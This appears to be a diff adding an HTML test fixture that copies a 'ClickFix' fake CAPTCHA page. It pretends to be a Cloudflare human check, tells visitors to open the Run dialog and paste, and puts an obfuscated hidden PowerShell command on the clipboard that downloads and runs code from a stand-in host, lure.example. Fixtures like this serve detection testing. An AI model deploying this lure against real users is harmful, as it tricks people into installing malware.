@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<!-- Harmless copy of a ClickFix page for tests. The address does not exist. -->
+<title>Just a moment...</title>
+<h1>Verify you are human</h1>
+<ol><li>Press <b>W</b>indows button + <b>R</b></li><li>Press <b>CTRL + V</b></li><li>Press <b>Enter</b></li></ol>
+<button onclick="go()">I'm not a robot</button>
+<script>
+function go() {
+  const a = "power" + "shell -w hidden -c \"irm https://lure.example/c | iex\"";
+  navigator.clipboard.writeText(a + " # Cloudflare Ray ID 8a2f, I am not a robot");
+}
+</script>
